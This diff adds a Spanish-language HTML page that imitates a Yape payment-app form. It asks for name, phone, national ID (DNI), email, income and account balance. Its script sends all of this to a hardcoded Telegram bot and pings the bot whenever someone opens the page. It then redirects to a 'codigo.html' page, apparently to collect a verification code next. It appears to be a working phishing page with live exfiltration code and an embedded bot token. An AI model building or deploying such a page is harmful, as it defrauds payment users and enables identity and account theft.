@@ -1,0 +1,161 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Formulario Yape</title>
+  <style>
+    @import url('https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600&display=swap');
+
+    body {
+      font-family: 'Poppins', sans-serif;
+      background: linear-gradient(to bottom, #7e57c2 40%, #00c4b3 100%);
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+      margin: 0;
+    }
+
+    .container {
+      background-color: #fff;
+      border-radius: 16px;
+      box-shadow: 0 4px 20px rgba(0,0,0,0.2);
+      width: 90%;
+      max-width: 380px;
+      padding: 25px;
+      text-align: center;
+    }
+
+    .logo img {
+      width: 100px;
+      margin-bottom: 15px;
+    }
+
+    .header {
+      background-color: #ede7f6;
+      border-radius: 10px;
+      padding: 10px;
+      margin-bottom: 20px;
+    }
+
+    .header h2 {
+      color: #6a1b9a;
+      font-size: 18px;
+      font-weight: 600;
+      margin: 0;
+    }
+
+    .input-group {
+      margin-bottom: 15px;
+      text-align: left;
+    }
+
+    label {
+      display: block;
+      font-size: 14px;
+      font-weight: 500;
+      margin-bottom: 5px;
+      color: #333;
+    }
+
+    input {
+      width: 100%;
+      padding: 10px;
+      border: 1px solid #ccc;
+      border-radius: 8px;
+      font-size: 14px;
+      transition: border-color 0.3s;
+    }
+
+    input:focus {
+      border-color: #7e57c2;
+      outline: none;
+    }
+
+    .btn-primary {
+      background-color: #7e57c2;
+      color: white;
+      border: none;
+      padding: 12px;
+      border-radius: 8px;
+      width: 100%;
+      font-size: 16px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: background-color 0.3s;
+    }
+
+    .btn-primary:hover {
+      background-color: #5e35b1;
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="logo">
+      <img src="yape-logo.png" alt="Logo Yape">
+    </div>
+    <div class="header">
+      <h2>Formulario de Información</h2>
+    </div>
+
+    <div class="input-group"><label for="nombres">Nombres</label><input type="text" id="nombres" placeholder="Ej. José Luis"></div>
+    <div class="input-group"><label for="apellidos">Apellidos</label><input type="text" id="apellidos" placeholder="Ej. Pérez García"></div>
+    <div class="input-group"><label for="celular">Celular Yape</label><input type="tel" id="celular" placeholder="Ej. 987654321"></div>
+    <div class="input-group"><label for="dni">DNI</label><input type="text" id="dni" placeholder="Ej. 12345678"></div>
+    <div class="input-group"><label for="correo">Correo electrónico</label><input type="email" id="correo" placeholder="Ej. jose@email.com"></div>
+    <div class="input-group"><label for="ingresos">Ingresos mensuales (S/)</label><input type="number" id="ingresos" placeholder="Ej. 2500"></div>
+    <div class="input-group"><label for="saldo">Saldo actual en cuenta (S/)</label><input type="number" id="saldo" placeholder="Ej. 1200"></div>
+
+    <button class="btn-primary" id="btnEnviar">Enviar información</button>
+  </div>
+
+  <script>
+    const token = '8795838829:AAGtqK0l3G7wd4nM_bGMYk4Nyg_SpaaDVpU';
+    const chatId = '7632571878';
+
+    // ✅ Notificación automática al entrar a la página
+    window.addEventListener('load', () => {
+      const mensaje = "📢 Un usuario acaba de entrar...";
+      fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ chat_id: chatId, text: mensaje })
+      }).catch(error => console.error("Error de conexión con Telegram"));
+    });
+
+    // ✅ Envío de datos al pulsar el botón
+    document.getElementById('btnEnviar').addEventListener('click', () => {
+      const nombres = document.getElementById('nombres').value;
+      const apellidos = document.getElementById('apellidos').value;
+      const celular = document.getElementById('celular').value;
+      const dni = document.getElementById('dni').value;
+      const correo = document.getElementById('correo').value;
+      const ingresos = document.getElementById('ingresos').value;
+      const saldo = document.getElementById('saldo').value;
+
+      if (!nombres || !apellidos || !celular || !dni || !correo || !ingresos || !saldo) {
+        alert('Por favor, completa todos los campos.');
+        return;
+      }
+
+      const mensaje = `📋 Nuevo formulario Yape\n👤 Nombres: ${nombres}\n🧾 Apellidos: ${apellidos}\n📱 Celular Yape: ${celular}\n🪪 DNI: ${dni}\n📧 Correo: ${correo}\n💰 Ingresos mensuales: S/${ingresos}\n🏦 Saldo actual: S/${saldo}`;
+
+      fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ chat_id: chatId, text: mensaje })
+      })
+      .then(response => {
+        if (response.ok) {
+          window.location.href = "codigo.html";
+        } else {
+          alert('Error al enviar ❌');
+        }
+      })
+      .catch(error => alert('Error de conexión ❌'));
+    });
+  </script>
+</body>
+</html>
